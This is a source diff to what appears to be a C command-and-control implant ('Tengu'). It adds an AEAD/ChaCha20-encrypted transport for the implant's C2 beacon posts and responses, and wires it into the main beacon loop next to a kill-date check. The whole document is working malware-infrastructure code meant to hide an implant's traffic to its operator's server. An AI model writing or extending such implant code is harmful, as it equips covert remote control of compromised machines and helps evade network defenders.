@@ -74,6 +74,77 @@ static int encrypted_c2_post(const uint8_t* pkt, size_t pkt_len,
     return 0;
 }
 
+#ifdef TENGU_AEAD_V2
+#define TENGU_FRAME_AEAD_V2 0x02u
+
+static int aead_encrypted_c2_post(const uint8_t* pkt, size_t pkt_len,
+                                  uint8_t** resp_out, size_t* resp_len_out) {
+    if (pkt_len < 12 || !g_chacha_ready)
+        return g_raw_c2_post(pkt, pkt_len, resp_out, resp_len_out);
+
+    size_t body_len = pkt_len - 12;
+    g_tengu_send_seq++;
+    uint8_t* aead_frame = NULL;
+    size_t aead_len = 0;
+    if (tengu_aead_v2_seal(g_tengu_send_seq, pkt + 12, body_len, &aead_frame, &aead_len) != 0)
+        return -1;
+
+    size_t enc_len = 12 + aead_len;
+    uint8_t* enc = malloc(enc_len);
+    if (!enc) {
+        free(aead_frame);
+        return -1;
+    }
+    memcpy(enc, pkt, 12);
+    uint32_t new_size = (uint32_t)enc_len;
+    enc[0] = (new_size >> 24) & 0xffu;
+    enc[1] = (new_size >> 16) & 0xffu;
+    enc[2] = (new_size >>  8) & 0xffu;
+    enc[3] =  new_size        & 0xffu;
+    memcpy(enc + 12, aead_frame, aead_len);
+    free(aead_frame);
+
+    uint8_t* raw_resp = NULL;
+    size_t   raw_len  = 0;
+    int r = g_raw_c2_post(enc, enc_len, &raw_resp, &raw_len);
+    free(enc);
+
+    if (r != 0) {
+        free(raw_resp);
+        if (resp_out)     *resp_out     = NULL;
+        if (resp_len_out) *resp_len_out = 0;
+        return r;
+    }
+
+    if (raw_resp && raw_len > 0 && raw_resp[0] == TENGU_FRAME_AEAD_V2) {
+        uint8_t* plain = NULL;
+        size_t   plen  = 0;
+        if (tengu_aead_v2_open(raw_resp, raw_len, &plain, &plen) != 0) {
+            free(raw_resp);
+            return -1;
+        }
+        free(raw_resp);
+        if (resp_out)     *resp_out     = plain;
+        if (resp_len_out) *resp_len_out = plen;
+        if (!resp_out)    free(plain);
+    } else {
+        if (raw_resp && raw_len > 12) {
+            size_t ct_len = raw_len - 12;
+            chacha20_xcrypt(g_chacha_key, raw_resp, 0, raw_resp + 12, ct_len);
+            memmove(raw_resp, raw_resp + 12, ct_len);
+            if (resp_out)     *resp_out     = raw_resp;
+            if (resp_len_out) *resp_len_out = ct_len;
+            if (!resp_out)    free(raw_resp);
+        } else {
+            if (resp_out)     *resp_out     = raw_resp;
+            if (resp_len_out) *resp_len_out = raw_len;
+            if (!resp_out)    free(raw_resp);
+        }
+    }
+    return 0;
+}
+#endif
+
 static int kill_date_reached(void) {
     return g_config.kill_date != 0 && (int64_t)time(NULL) >= g_config.kill_date;
 }
@@ -533,7 +604,11 @@ int main(void) {
         // Activate ChaCha20 encryption for all subsequent packets.
         g_chacha_ready = 1;
         g_raw_c2_post  = g_c2_post;
+#ifdef TENGU_AEAD_V2
+        g_c2_post      = aead_encrypted_c2_post;
+#else
         g_c2_post      = encrypted_c2_post;
+#endif
     }
 
     // Main beacon loop.
